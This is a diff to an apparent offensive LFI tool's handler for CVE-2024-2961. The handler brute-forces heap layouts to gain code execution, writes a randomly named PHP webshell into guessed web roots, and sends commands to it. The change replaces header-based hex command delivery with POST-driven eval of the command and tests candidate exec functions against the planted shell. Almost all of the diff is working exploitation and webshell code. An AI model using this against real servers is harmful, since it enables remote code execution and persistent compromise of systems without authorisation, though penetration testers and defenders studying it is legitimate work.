@@ -1,5 +1,5 @@
 # BTteaLFI
-# Copyright (C) 2024-2025 BTtea
+# Copyright (C) 2024-2027 BTtea
 #
 # This file is licensed under GPLv2. See LICENSE.txt for details.
 
@@ -187,14 +187,16 @@ class Cve2024_2961Handler(BaseRceHandler):
     def execute(self, cmd):
         # Mode 1: webshell via HTTP
         if self._shell_url:
-            hex_cmd = cmd.encode().hex()
-            self.logger.payload(
-                f'{self._shell_url} (header) X-C: {hex_cmd}')
+            post_param = self._build_eval_post(cmd)
+            self.logger.payload(self._shell_url)
             try:
                 resp = self.client.send_request(
                     url_override=self._shell_url,
-                    extra_headers={'X-C': hex_cmd},
-                    method_override='GET')
+                    method_override='POST',
+                    post_override=post_param,
+                    extra_headers={
+                        'Content-Type':
+                        'application/x-www-form-urlencoded'})
             except Exception:
                 resp = None
             if resp == 'Q':
@@ -205,15 +207,7 @@ class Cve2024_2961Handler(BaseRceHandler):
 
         # Mode 2: webshell via LFI include
         if self._shell_path:
-            hex_cmd = cmd.encode().hex()
-            resp = self._send_lfi(
-                self._shell_path,
-                extra_headers={'X-C': hex_cmd})
-            if resp == 'Q':
-                return 'Q'
-            if resp is None:
-                return None
-            return self._extract_output(resp.body)
+            return self._send_eval_lfi(self._shell_path, cmd)
 
         # Mode 3: direct pwn — run command via fresh exploit each time
         if self._direct_pwn:
@@ -679,39 +673,29 @@ class Cve2024_2961Handler(BaseRceHandler):
                 'no web root candidates to try')
             return False
 
-        for func_name in self._get_available_exec_funcs():
-            self._shell_name = _random_shell_name() + '.php'
-            exec_code = self._php_exec_code(
-                func_name,
-                'hex2bin($_SERVER["HTTP_X_C"])')
-            shell_code = (
-                f'<?php echo"{self.prefix_marker}";'
-                f'{exec_code};'
-                f'echo"{self.suffix_marker}";die;?>'
+        self._shell_name = _random_shell_name() + '.php'
+        shell_code = self._eval_stub()
+
+        for web_root in candidates:
+            self.logger.info(
+                f'trying web root: {web_root}')
+            write_cmd = (
+                f"echo -n '{shell_code}' > "
+                f"{web_root}/{self._shell_name}"
             )
 
-            for web_root in candidates:
-                self.logger.info(
-                    f'trying web root: {web_root} '
-                    f'({func_name})')
-                write_cmd = (
-                    f"echo -n '{shell_code}' > "
-                    f"{web_root}/{self._shell_name}"
-                )
-
-                EXPLOIT_ROUNDS = 10
-                for rnd in range(EXPLOIT_ROUNDS):
-                    for heap_addr, symbols in all_combos:
-                        for layout in self.HEAP_LAYOUTS:
-                            for pad in (20, 30, 40):
-                                ok = self._attempt_exploit(
-                                    heap_addr, symbols,
-                                    layout, pad,
-                                    write_cmd, web_root)
-                                if ok:
-                                    self._exec_func = func_name
-                                    self._web_root = web_root
-                                    return True
+            EXPLOIT_ROUNDS = 10
+            for rnd in range(EXPLOIT_ROUNDS):
+                for heap_addr, symbols in all_combos:
+                    for layout in self.HEAP_LAYOUTS:
+                        for pad in (20, 30, 40):
+                            ok = self._attempt_exploit(
+                                heap_addr, symbols,
+                                layout, pad,
+                                write_cmd, web_root)
+                            if ok:
+                                self._web_root = web_root
+                                return True
 
         self._shell_name = None
         return False
@@ -793,33 +777,44 @@ class Cve2024_2961Handler(BaseRceHandler):
         base = f'{t.protocol}://{t.netloc}'
         shell_url = f'{base}/{self._shell_name}'
         test_marker = random_string()
-        hex_test = f'echo {test_marker}'.encode().hex()
 
-        try:
-            resp2 = self.client.send_request(
-                url_override=shell_url,
-                extra_headers={'X-C': hex_test},
-                method_override='GET')
-        except Exception:
-            resp2 = None
+        for func_name in self._get_available_exec_funcs():
+            post_param = self._build_eval_post(
+                f'echo {test_marker}', func_name=func_name)
+            try:
+                resp2 = self.client.send_request(
+                    url_override=shell_url,
+                    method_override='POST',
+                    post_override=post_param,
+                    extra_headers={
+                        'Content-Type':
+                        'application/x-www-form-urlencoded'})
+            except Exception:
+                resp2 = None
 
-        if resp2 and resp2.body and test_marker in resp2.body:
-            self.logger.info(
-                f'webshell at {shell_url}', bold=True)
-            self._shell_url = shell_url
-            return True
+            if resp2 and resp2.body:
+                output = self._extract_output(resp2.body)
+                if output and test_marker in output:
+                    self._exec_func = func_name
+                    self.logger.info(
+                        f'webshell at {shell_url} '
+                        f'({func_name})', bold=True)
+                    self._shell_url = shell_url
+                    return True
 
         # Fallback: try via LFI include (in case include() is used)
         self._shell_path = (
             f'{web_root}/{self._shell_name}')
-        resp3 = self._send_lfi(
-            self._shell_path,
-            extra_headers={'X-C': hex_test})
-        if resp3 and resp3 != 'Q' and resp3.body:
-            if test_marker in resp3.body:
+        for func_name in self._get_available_exec_funcs():
+            output = self._send_eval_lfi(
+                self._shell_path,
+                f'echo {test_marker}',
+                func_name=func_name)
+            if output and test_marker in output:
+                self._exec_func = func_name
                 self.logger.info(
-                    f'webshell at {self._shell_path}',
-                    bold=True)
+                    f'webshell at {self._shell_path} '
+                    f'({func_name})', bold=True)
                 self._shell_url = None
                 return True
 
